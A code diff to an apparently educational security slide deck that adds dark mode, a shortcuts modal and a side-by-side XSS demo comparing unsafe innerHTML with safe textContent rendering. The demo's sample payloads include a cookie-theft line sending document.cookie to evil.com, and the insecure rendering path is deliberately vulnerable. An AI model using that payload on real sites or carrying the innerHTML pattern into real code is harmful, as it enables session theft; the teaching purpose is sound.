@@ -11,13 +11,13 @@
 /* Clean, projection-optimized design */
 :root {
   /* Light theme with cohesive pastel palette for projection */
-  --bg: #ffffff; 
-  --bg-elev: #f8fafc; 
+  --bg: #ffffff;
+  --bg-elev: #f8fafc;
   --bg-card: #f1f5f9;
-  --text: #0f172a; 
-  --text-dim: #475569; 
+  --text: #0f172a;
+  --text-dim: #475569;
   --text-muted: #64748b;
-  
+
   /* Cohesive pastel palette */
   --pastel-blue: #93c5fd;
   --pastel-indigo: #a5b4fc;
@@ -26,22 +26,62 @@
   --pastel-green: #86efac;
   --pastel-orange: #fdba74;
   --pastel-red: #fca5a5;
-  
+
   /* Primary accent colors for interactive elements */
   --accent-primary: #3b82f6;
   --accent-secondary: #8b5cf6;
   --accent-success: #10b981;
   --accent-warning: #f59e0b;
   --accent-danger: #ef4444;
-  
+
   /* Default accent (will be overridden per slide) */
-  --accent: var(--accent-primary); 
+  --accent: var(--accent-primary);
   --accent-dim: #2563eb;
   --accent-rgb: 59, 130, 246;
-  
-  --border: #e2e8f0; 
+
+  --border: #e2e8f0;
   --subtle: #f1f5f9;
   --shadow: 0 4px 16px rgba(0, 0, 0, 0.1);
+}
+
+/* Dark mode theme */
+[data-theme="dark"] {
+  --bg: #0f172a;
+  --bg-elev: #1e293b;
+  --bg-card: #334155;
+  --text: #f1f5f9;
+  --text-dim: #94a3b8;
+  --text-muted: #64748b;
+  --border: #475569;
+  --subtle: #1e293b;
+  --shadow: 0 4px 16px rgba(0, 0, 0, 0.4);
+
+  /* Brighter accents for dark mode */
+  --accent-primary: #60a5fa;
+  --accent-secondary: #a78bfa;
+  --accent-success: #34d399;
+  --accent-warning: #fbbf24;
+  --accent-danger: #f87171;
+}
+
+/* Auto dark mode based on system preference (when no explicit theme set) */
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme]) {
+    --bg: #0f172a;
+    --bg-elev: #1e293b;
+    --bg-card: #334155;
+    --text: #f1f5f9;
+    --text-dim: #94a3b8;
+    --text-muted: #64748b;
+    --border: #475569;
+    --subtle: #1e293b;
+    --shadow: 0 4px 16px rgba(0, 0, 0, 0.4);
+    --accent-primary: #60a5fa;
+    --accent-secondary: #a78bfa;
+    --accent-success: #34d399;
+    --accent-warning: #fbbf24;
+    --accent-danger: #f87171;
+  }
 }
 
 * { box-sizing: border-box; }
@@ -397,11 +437,186 @@ a:hover {
   --accent-rgb: 245, 158, 11;
   --accent-pastel: var(--pastel-orange);
 }
-.slide[data-color="red"] { 
-  --accent: var(--accent-danger); 
+.slide[data-color="red"] {
+  --accent: var(--accent-danger);
   --accent-dim: #dc2626;
   --accent-rgb: 239, 68, 68;
   --accent-pastel: var(--pastel-red);
+}
+
+/* Theme toggle button */
+.theme-toggle {
+  position: fixed;
+  bottom: 20px;
+  right: 20px;
+  width: 40px;
+  height: 40px;
+  border-radius: 50%;
+  border: none;
+  background: var(--bg-card);
+  color: var(--text);
+  cursor: pointer;
+  z-index: 50;
+  box-shadow: var(--shadow);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 1.2rem;
+  transition: all 200ms ease;
+}
+
+.theme-toggle:hover {
+  transform: scale(1.1);
+  box-shadow: 0 8px 24px rgba(0,0,0,0.2);
+}
+
+.theme-toggle .icon-sun,
+.theme-toggle .icon-moon {
+  position: absolute;
+  transition: opacity 200ms ease, transform 200ms ease;
+}
+
+.theme-toggle .icon-moon { opacity: 1; transform: rotate(0deg); }
+.theme-toggle .icon-sun { opacity: 0; transform: rotate(-90deg); }
+
+[data-theme="dark"] .theme-toggle .icon-moon { opacity: 0; transform: rotate(90deg); }
+[data-theme="dark"] .theme-toggle .icon-sun { opacity: 1; transform: rotate(0deg); }
+
+/* Help button */
+.help-toggle {
+  position: fixed;
+  bottom: 20px;
+  right: 70px;
+  width: 40px;
+  height: 40px;
+  border-radius: 50%;
+  border: none;
+  background: var(--bg-card);
+  color: var(--text);
+  cursor: pointer;
+  z-index: 50;
+  box-shadow: var(--shadow);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 1rem;
+  font-weight: 700;
+  transition: all 200ms ease;
+}
+
+.help-toggle:hover {
+  transform: scale(1.1);
+  background: var(--accent);
+  color: white;
+}
+
+/* Keyboard shortcuts modal */
+.shortcuts-modal {
+  position: fixed;
+  inset: 0;
+  z-index: 100;
+  display: none;
+  align-items: center;
+  justify-content: center;
+  padding: 2rem;
+}
+
+.shortcuts-modal.show {
+  display: flex;
+}
+
+.shortcuts-overlay {
+  position: absolute;
+  inset: 0;
+  background: rgba(0,0,0,0.5);
+  backdrop-filter: blur(4px);
+}
+
+.shortcuts-content {
+  position: relative;
+  background: var(--bg);
+  border-radius: 16px;
+  padding: 2rem;
+  max-width: 500px;
+  width: 100%;
+  box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+  border: 1px solid var(--border);
+}
+
+.shortcuts-header {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  margin-bottom: 1.5rem;
+  padding-bottom: 1rem;
+  border-bottom: 1px solid var(--border);
+}
+
+.shortcuts-header h3 {
+  margin: 0;
+  font-size: 1.25rem;
+  color: var(--text);
+}
+
+.shortcuts-close {
+  background: none;
+  border: none;
+  font-size: 1.5rem;
+  cursor: pointer;
+  color: var(--text-muted);
+  padding: 0.25rem;
+  line-height: 1;
+  transition: color 150ms ease;
+}
+
+.shortcuts-close:hover {
+  color: var(--text);
+}
+
+.shortcuts-list {
+  display: grid;
+  gap: 0.75rem;
+}
+
+.shortcut-item {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  padding: 0.5rem 0;
+}
+
+.shortcut-keys {
+  display: flex;
+  gap: 0.5rem;
+}
+
+.shortcut-key {
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  min-width: 2rem;
+  padding: 0.25rem 0.5rem;
+  background: var(--bg-card);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  font-family: inherit;
+  font-size: 0.85rem;
+  font-weight: 600;
+  color: var(--text);
+}
+
+.shortcut-desc {
+  color: var(--text-dim);
+  font-size: 0.95rem;
+}
+
+.shortcuts-footer {
+  margin-top: 1.5rem;
+  padding-top: 1rem;
+  border-top: 1px solid var(--border);
+  text-align: center;
+  color: var(--text-muted);
+  font-size: 0.85rem;
 }
 
 /* Slide-specific styling */
@@ -2057,17 +2272,87 @@ button:disabled {
 }
 
 /* XSS Demo specific */
-.demo-inputs, .demo-output { 
-  margin: 1rem 0; 
+.demo-inputs, .demo-output {
+  margin: 1rem 0;
 }
-.demo-buttons { 
-  display: flex; 
-  gap: 0.75rem; 
-  margin-top: 1rem; 
-  flex-wrap: wrap; 
+.demo-buttons {
+  display: flex;
+  gap: 0.75rem;
+  margin-top: 1rem;
+  flex-wrap: wrap;
   align-items: center;
 }
-/* Legacy button overrides - handled by unified styling above */
+
+/* XSS Side-by-side comparison */
+.xss-comparison {
+  display: grid;
+  grid-template-columns: 1fr 1fr;
+  gap: 1rem;
+  margin: 1rem 0;
+}
+
+.xss-side {
+  display: flex;
+  flex-direction: column;
+}
+
+.side-header {
+  padding: 0.5rem 0.75rem;
+  font-weight: 700;
+  font-size: 0.85rem;
+  border-radius: 6px 6px 0 0;
+  text-align: center;
+}
+
+.side-header.danger {
+  background: rgba(239, 68, 68, 0.15);
+  color: var(--accent-danger);
+  border: 1px solid var(--accent-danger);
+  border-bottom: none;
+}
+
+.side-header.safe {
+  background: rgba(16, 185, 129, 0.15);
+  color: var(--accent-success);
+  border: 1px solid var(--accent-success);
+  border-bottom: none;
+}
+
+.xss-comparison .xss-output {
+  border-radius: 0 0 6px 6px;
+  margin-top: 0;
+  min-height: 80px;
+  flex: 1;
+}
+
+.xss-comparison .xss-output::before {
+  display: none;
+}
+
+.code-preview {
+  margin-top: 1rem;
+  padding: 0.75rem;
+  background: var(--bg-elev);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  font-size: 0.85rem;
+}
+
+.code-preview code {
+  display: block;
+  margin-top: 0.5rem;
+  padding: 0.5rem;
+  background: var(--bg-card);
+  border-radius: 4px;
+  word-break: break-all;
+  white-space: pre-wrap;
+}
+
+@media (max-width: 600px) {
+  .xss-comparison {
+    grid-template-columns: 1fr;
+  }
+}
 
 .xss-output { 
   padding: 1rem; 
@@ -3171,24 +3456,38 @@ input[type="file"]:hover {
   <div id="xssMount" class="demo">
     <h4>XSS Protection Demo</h4>
     <div class="demo-inputs">
-      <label for="xssInput"><strong>Try some HTML/JS</strong></label>
-      <textarea id="xssInput" rows="4" placeholder="Try: &lt;img src=x onerror=alert('XSS!')&gt;"></textarea>
+      <label for="xssInput"><strong>Enter some HTML/JS to test:</strong></label>
+      <textarea id="xssInput" rows="3" placeholder="Try: &lt;img src=x onerror=alert('XSS!')&gt;"></textarea>
       <div class="demo-buttons">
-        <button id="btnInsecure" class="danger-btn">Render (insecure)</button>
-        <button id="btnSecure" class="safe-btn">Render (escaped)</button>
+        <button id="btnCompare" class="warning-btn">Compare Both</button>
+        <button id="btnInsecure" class="danger-btn">Insecure Only</button>
+        <button id="btnSecure" class="safe-btn">Secure Only</button>
         <button id="btnClear">Clear</button>
       </div>
     </div>
-    <div class="demo-output">
+    <div class="xss-comparison" id="xssComparison" style="display:none;">
+      <div class="xss-side insecure-side">
+        <div class="side-header danger">Insecure: innerHTML</div>
+        <div id="xssOutInsecure" class="xss-output insecure"></div>
+      </div>
+      <div class="xss-side secure-side">
+        <div class="side-header safe">Secure: textContent</div>
+        <div id="xssOutSecure" class="xss-output secure"></div>
+      </div>
+    </div>
+    <div class="demo-output" id="xssSingleOutput">
       <strong>Output</strong>
       <div id="xssOut"></div>
+    </div>
+    <div id="xssCodePreview" class="code-preview" style="display:none;">
+      <strong>Escaped HTML preview:</strong>
+      <code id="xssEscapedCode"></code>
     </div>
   </div>
   <details class="notes">
     <summary>Speaker notes</summary>
     <ul>
-      <li>Show an <code>&lt;img onerror&gt;</code> payload executing in the insecure path</li>
-      <li>Toggle to the secure path to see proper escaping</li>
+      <li>Use "Compare Both" to show side-by-side: insecure (innerHTML) vs secure (textContent)</li>
       <li>Demo the "Cookie Theft" payload - explain how this steals session cookies</li>
       <li><strong>Important:</strong> CORS doesn't prevent XSS cookie theft because the malicious script runs on your own domain (same-origin)</li>
       <li><strong>What prevents cookie theft:</strong> CSP (blocks script execution), HttpOnly cookies (prevents document.cookie access), input sanitization</li>
@@ -3686,6 +3985,59 @@ input[type="file"]:hover {
       </div>
     </div>
 
+    <!-- Theme toggle button -->
+    <button id="themeToggle" class="theme-toggle" aria-label="Toggle dark mode">
+      <span class="icon-sun">&#9728;</span>
+      <span class="icon-moon">&#9790;</span>
+    </button>
+
+    <!-- Help toggle button -->
+    <button id="helpToggle" class="help-toggle" aria-label="Show keyboard shortcuts">?</button>
+
+    <!-- Keyboard shortcuts modal -->
+    <div id="shortcutsModal" class="shortcuts-modal">
+      <div class="shortcuts-overlay" onclick="closeShortcutsModal()"></div>
+      <div class="shortcuts-content">
+        <div class="shortcuts-header">
+          <h3>Keyboard Shortcuts</h3>
+          <button class="shortcuts-close" onclick="closeShortcutsModal()" aria-label="Close">&times;</button>
+        </div>
+        <div class="shortcuts-list">
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">J</span><span class="shortcut-key">&#8595;</span><span class="shortcut-key">Space</span></span>
+            <span class="shortcut-desc">Next slide</span>
+          </div>
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">K</span><span class="shortcut-key">&#8593;</span></span>
+            <span class="shortcut-desc">Previous slide</span>
+          </div>
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">Home</span></span>
+            <span class="shortcut-desc">First slide</span>
+          </div>
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">End</span></span>
+            <span class="shortcut-desc">Last slide</span>
+          </div>
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">D</span></span>
+            <span class="shortcut-desc">Toggle dark mode</span>
+          </div>
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">?</span></span>
+            <span class="shortcut-desc">Show this help</span>
+          </div>
+          <div class="shortcut-item">
+            <span class="shortcut-keys"><span class="shortcut-key">Esc</span></span>
+            <span class="shortcut-desc">Close modal</span>
+          </div>
+        </div>
+        <div class="shortcuts-footer">
+          Hover over slide indicator (bottom-left) for table of contents
+        </div>
+      </div>
+    </div>
+
     <script>
 // Minimal client script: progress and navigation (light mode only)
 
@@ -3840,6 +4192,16 @@ function checkContentOverflow() {
 function initKeyboardNav() {
   window.addEventListener('keydown', (e) => {
     if (['INPUT', 'TEXTAREA'].includes((e.target && e.target.tagName) || '')) return;
+
+    // Check if shortcuts modal is open
+    const shortcutsModal = $('#shortcutsModal');
+    if (shortcutsModal && shortcutsModal.classList.contains('show')) {
+      if (e.key === 'Escape') {
+        closeShortcutsModal();
+      }
+      return;
+    }
+
     if (e.key === 'j' || e.key === 'ArrowDown' || e.key === 'PageDown' || e.key === ' ') {
       e.preventDefault();
       nextSection(1);
@@ -3857,8 +4219,67 @@ function initKeyboardNav() {
       const s = getSections();
       s[s.length - 1]?.scrollIntoView({ behavior: 'smooth' });
     }
+    if (e.key === 'd' || e.key === 'D') {
+      toggleTheme();
+    }
+    if (e.key === '?') {
+      e.preventDefault();
+      openShortcutsModal();
+    }
   });
 }
+
+// Theme management
+function initTheme() {
+  const toggle = $('#themeToggle');
+  if (!toggle) return;
+
+  // Load saved theme or detect system preference
+  const savedTheme = localStorage.getItem('theme');
+  if (savedTheme) {
+    document.documentElement.setAttribute('data-theme', savedTheme);
+  }
+
+  toggle.addEventListener('click', toggleTheme);
+}
+
+function toggleTheme() {
+  const root = document.documentElement;
+  const currentTheme = root.getAttribute('data-theme');
+  const newTheme = currentTheme === 'dark' ? 'light' : 'dark';
+
+  root.setAttribute('data-theme', newTheme);
+  localStorage.setItem('theme', newTheme);
+}
+
+// Shortcuts modal
+function initShortcutsModal() {
+  const helpToggle = $('#helpToggle');
+  if (helpToggle) {
+    helpToggle.addEventListener('click', openShortcutsModal);
+  }
+}
+
+function openShortcutsModal() {
+  const modal = $('#shortcutsModal');
+  if (modal) {
+    modal.classList.add('show');
+    document.body.style.overflow = 'hidden';
+  }
+}
+
+function closeShortcutsModal() {
+  const modal = $('#shortcutsModal');
+  if (modal) {
+    modal.classList.remove('show');
+    document.body.style.overflow = '';
+  }
+}
+
+// Make functions globally available
+window.openShortcutsModal = openShortcutsModal;
+window.closeShortcutsModal = closeShortcutsModal;
+window.toggleTheme = toggleTheme;
 
 function initSnapWheel() {
   const scroller = getScroller();
@@ -4007,6 +4428,8 @@ function main() {
     initSnapWheel();
     initTOC();
     initViewportStabilization();
+    initTheme();
+    initShortcutsModal();
     
     // Auto-show timeline on interaction
     let uiTimer = null;
@@ -4385,75 +4808,123 @@ function initRLSDemo() {
   securityWarning.style.display = 'none';
 }
 
-// XSS Demo (Enhanced from existing)
+// XSS Demo (Enhanced with side-by-side comparison)
 function initXSSDemo() {
   const input = document.getElementById('xssInput');
   const output = document.getElementById('xssOut');
+  const outputInsecure = document.getElementById('xssOutInsecure');
+  const outputSecure = document.getElementById('xssOutSecure');
+  const comparison = document.getElementById('xssComparison');
+  const singleOutput = document.getElementById('xssSingleOutput');
+  const codePreview = document.getElementById('xssCodePreview');
+  const escapedCode = document.getElementById('xssEscapedCode');
+  const btnCompare = document.getElementById('btnCompare');
   const btnInsecure = document.getElementById('btnInsecure');
   const btnSecure = document.getElementById('btnSecure');
   const btnClear = document.getElementById('btnClear');
-  
+
   if (!input || !output) return;
 
-  btnInsecure?.addEventListener('click', () => {
-    // Intentionally unsafe for demo
-    const userInput = input.value;
-    output.innerHTML = userInput;
-    output.className = 'xss-output insecure';
-    
-    // Simulate XSS execution for demo purposes
-    // Check if input contains XSS patterns and simulate their execution
+  function escapeHtml(text) {
+    const div = document.createElement('div');
+    div.textContent = text;
+    return div.innerHTML;
+  }
+
+  function showXSSWarning(container, userInput) {
     if (userInput.includes('<script>') || userInput.includes('onerror=') || userInput.includes('onload=') || userInput.includes('document.cookie') || userInput.includes('fetch(')) {
-      // Add visual indicator that XSS would have executed
       setTimeout(() => {
-        // Show XSS execution warning
         const xssWarning = document.createElement('div');
         xssWarning.className = 'xss-executed';
-        
-        // Check if it's a cookie theft attack for specific warning
-        let warningMessage = '🚨 XSS EXECUTED! In a real app, malicious code would run here! 🚨';
+        let warningMessage = '🚨 XSS EXECUTED!';
         if (userInput.includes('document.cookie') || userInput.includes('fetch(')) {
-          warningMessage = '🍪 COOKIE THEFT ATTACK! Session cookies would be stolen and sent to evil.com! 🚨';
+          warningMessage = '🍪 COOKIE THEFT!';
         }
-        
         xssWarning.innerHTML = warningMessage;
         xssWarning.style.cssText = `
-          background: red; 
-          color: white; 
-          padding: 10px; 
-          border: 2px solid darkred; 
-          border-radius: 5px; 
-          margin: 10px 0; 
+          background: #ef4444;
+          color: white;
+          padding: 8px;
+          border: 2px solid #dc2626;
+          border-radius: 5px;
+          margin: 10px 0;
           animation: pulse 1s infinite;
           font-weight: bold;
+          text-align: center;
         `;
-        output.appendChild(xssWarning);
-        
-        // Simulate page background flash
-        document.body.style.backgroundColor = '#ff000033';
-        setTimeout(() => {
-          document.body.style.backgroundColor = '';
-        }, 1000);
-        
-        // Show alert after visual effects
-        setTimeout(() => {
-          alert('🚨 XSS Attack Simulated! In a real application, malicious JavaScript would have executed.');
-        }, 500);
-        
+        container.appendChild(xssWarning);
       }, 100);
+    }
+  }
+
+  // Compare both side-by-side
+  btnCompare?.addEventListener('click', () => {
+    const userInput = input.value;
+    if (!userInput.trim()) return;
+
+    // Show comparison view, hide single output
+    if (comparison) comparison.style.display = 'grid';
+    if (singleOutput) singleOutput.style.display = 'none';
+    if (codePreview) codePreview.style.display = 'block';
+
+    // Insecure side - innerHTML
+    if (outputInsecure) {
+      outputInsecure.innerHTML = userInput;
+      showXSSWarning(outputInsecure, userInput);
+    }
+
+    // Secure side - textContent
+    if (outputSecure) {
+      outputSecure.textContent = userInput;
+    }
+
+    // Show escaped code preview
+    if (escapedCode) {
+      escapedCode.textContent = escapeHtml(userInput);
     }
   });
 
+  btnInsecure?.addEventListener('click', () => {
+    const userInput = input.value;
+    if (!userInput.trim()) return;
+
+    // Show single output, hide comparison
+    if (comparison) comparison.style.display = 'none';
+    if (singleOutput) singleOutput.style.display = 'block';
+    if (codePreview) codePreview.style.display = 'none';
+
+    output.innerHTML = userInput;
+    output.className = 'xss-output insecure';
+    showXSSWarning(output, userInput);
+  });
+
   btnSecure?.addEventListener('click', () => {
-    // Safe text content
-    output.textContent = input.value;
+    const userInput = input.value;
+    if (!userInput.trim()) return;
+
+    // Show single output, hide comparison
+    if (comparison) comparison.style.display = 'none';
+    if (singleOutput) singleOutput.style.display = 'block';
+    if (codePreview) codePreview.style.display = 'block';
+
+    output.textContent = userInput;
     output.className = 'xss-output secure';
+
+    // Show escaped code preview
+    if (escapedCode) {
+      escapedCode.textContent = escapeHtml(userInput);
+    }
   });
 
   btnClear?.addEventListener('click', () => {
     input.value = '';
     output.textContent = '';
     output.className = '';
+    if (outputInsecure) outputInsecure.innerHTML = '';
+    if (outputSecure) outputSecure.textContent = '';
+    if (comparison) comparison.style.display = 'none';
+    if (singleOutput) singleOutput.style.display = 'block';
+    if (codePreview) codePreview.style.display = 'none';
   });
 
   // Add sample XSS payloads
@@ -4470,7 +4941,7 @@ function initXSSDemo() {
       </div>
     </details>
   `;
-  
+
   // Add event listeners for sample buttons
   const sampleButtons = samplesDiv.querySelectorAll('button[data-payload]');
   sampleButtons.forEach(btn => {
@@ -4478,13 +4949,13 @@ function initXSSDemo() {
       const payload = btn.dataset.payload;
       switch(payload) {
         case 'image':
-          input.value = '<img src=x onerror="this.style.backgroundColor=\'red\'; this.style.width=\'200px\'; this.style.height=\'50px\'; this.innerHTML=\'🚨 XSS EXECUTED! 🚨\';">';
+          input.value = '<img src=x onerror="this.style.backgroundColor=\'red\'; this.style.width=\'200px\'; this.style.height=\'50px\';">';
           break;
         case 'script':
-          input.value = '<script>document.body.style.backgroundColor="red"; setTimeout(() => document.body.style.backgroundColor="", 2000);<\/script>';
+          input.value = '<script>alert("XSS")<\/script>';
           break;
         case 'svg':
-          input.value = '<svg onload="this.innerHTML=\'<text x=10 y=20 fill=red>🚨 XSS EXECUTED! 🚨</text>\'; this.style.backgroundColor=\'yellow\';" width="200" height="30">';
+          input.value = '<svg onload="this.innerHTML=\'<text x=10 y=20 fill=red>XSS!</text>\';" width="200" height="30">';
           break;
         case 'cookie':
           input.value = '<img src=x onerror="fetch(\'https://evil.com/steal?cookie=\' + document.cookie)">';
@@ -4492,7 +4963,7 @@ function initXSSDemo() {
       }
     });
   });
-  
+
   input.parentNode.appendChild(samplesDiv);
 }
 
@@ -4990,12 +5461,7 @@ function initMindsetDemo() {
   if (typeof window !== 'undefined') {
     window.showThinking = function(type) {
       const output = document.getElementById('thinkingOutput');
-      if (!output) {
-        console.log('thinkingOutput element not found');
-        return;
-      }
-      
-      console.log('showThinking called with type:', type);
+      if (!output) return;
       
       if (type === 'developer') {
         output.innerHTML = `
